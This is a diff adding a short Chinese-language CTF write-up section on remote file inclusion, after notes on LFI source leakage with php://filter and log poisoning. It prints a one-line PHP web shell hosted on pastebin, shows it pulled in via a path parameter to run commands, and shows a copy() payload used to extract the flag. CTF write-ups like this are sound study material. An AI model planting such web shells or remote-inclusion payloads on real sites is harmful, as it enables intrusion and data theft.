@@ -44,3 +44,19 @@
 - **源码泄露是第一生产力**：在 CTF 和真实渗透中，拿到源码就等于拿到了一半的分数。`php://filter` 是 LFI 题目里神挡杀神、佛挡杀佛的利器。
 - **开发者思维**：出题人可能把 flag 藏在了数据库连接配置文件（`db.php`）里，这是模拟真实开发中密码硬编码的漏洞。
 - **绕过思路的优化**：虽然这题可以通过日志投毒（修改 UA + 包含日志）强行 RCE，但直接读取配置文件（`db.php`）不仅速度更快，而且完美避开了正则和关键字过滤的坑。
+
+## RFI is fun
+**考点**：远程文件控制
+
+**steps**:
+- 尝试`php data `为协议失败
+- 推测`flag.*`读取为空白-> `include`
+- 在`pastebin`上创建名为shell.txt文件，写入`<?= system($_GET['cmd']); ?>`得到其网址（我忘了hhh）
+- 尝试`/?path=url....../raw/....&cmd=ls`得到`flag.php index.php`
+- `&cmd=cat%20flag.php` 被禁 使用 flag.* 读取空白
+- 决定使用复制->在pastebin上类似地`shell.txt`,写入`<?= copy('flag.php', '1.txt'); ?>`
+- `/?path=....`后不报错
+- 直接删去path加上`/1.txt`得到flag
+
+**总结**：
+- 这次是真的有趣，flag需要复制
